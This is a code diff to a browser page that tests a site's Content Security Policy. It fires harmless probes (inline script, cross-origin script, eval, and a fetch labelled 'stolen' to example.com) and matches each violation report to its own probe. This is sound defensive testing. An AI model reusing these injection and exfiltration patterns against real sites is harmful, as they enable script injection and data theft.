@@ -51,9 +51,14 @@
 
   const PROBE_URL = 'https://example.com/probe';
 
+  // Each attack only counts its own violation, so an unrelated block can't stand in for it.
+  const isProbe = v => new URL(v.blockedURI, location.href).origin === new URL(PROBE_URL).origin;
+  const isScript = v => v.effectiveDirective.startsWith('script-src');
+
   const probes = [
     {
       name: 'Run an injected inline script',
+      match: v => isScript(v) && v.blockedURI === 'inline',
       attempt() {
         const script = document.createElement('script');
         script.textContent = 'window.cspProbeRan = true;';
@@ -63,6 +68,7 @@
     },
     {
       name: 'Load a script from another site',
+      match: v => isScript(v) && isProbe(v),
       attempt() {
         const script = document.createElement('script');
         script.src = `${PROBE_URL}.js`;
@@ -72,6 +78,7 @@
     },
     {
       name: 'Run a string as code with eval()',
+      match: v => isScript(v) && v.blockedURI !== 'inline' && !isProbe(v),
       attempt() {
         try {
           (0, eval)('window.cspProbeRan = true;');
@@ -82,8 +89,9 @@
     },
     {
       name: 'Send data to another site',
+      match: v => v.effectiveDirective === 'connect-src' && isProbe(v),
       attempt() {
-        fetch(`${PROBE_URL}?stolen=nothing`, { mode: 'no-cors' }).catch(() => {});
+        fetch(`${PROBE_URL}?stolen=nothing`, { mode: 'no-cors' }).then(() => { window.cspProbeRan = true; }, () => {});
       },
     },
   ];
@@ -91,6 +99,7 @@
   function runProbe(probe) {
     return new Promise(resolve => {
       const onViolation = e => {
+        if (!probe.match(e)) return;
         clearTimeout(timer);
         document.removeEventListener('securitypolicyviolation', onViolation);
         resolve(e);
@@ -98,9 +107,10 @@
       const timer = setTimeout(() => {
         document.removeEventListener('securitypolicyviolation', onViolation);
         resolve(null);
-      }, 1200);
+      }, 2500);
 
       document.addEventListener('securitypolicyviolation', onViolation);
+      window.cspProbeRan = false;
       probe.attempt();
     });
   }
@@ -128,7 +138,6 @@
   runBtn.addEventListener('click', async () => {
     runBtn.disabled = true;
     results.textContent = '';
-    window.cspProbeRan = false;
 
     for (const probe of probes) {
       const row = addRow(probe.name);
@@ -138,6 +147,9 @@
         row.status.textContent = 'Blocked';
         row.status.classList.add('blocked');
         row.detail.textContent = `${violation.effectiveDirective} stopped ${violation.blockedURI}`;
+      } else if (!window.cspProbeRan) {
+        row.status.textContent = 'No answer';
+        row.detail.textContent = 'The browser reported nothing, and the attack didn\'t run';
       } else {
         row.status.textContent = 'Not blocked';
         row.status.classList.add('allowed');
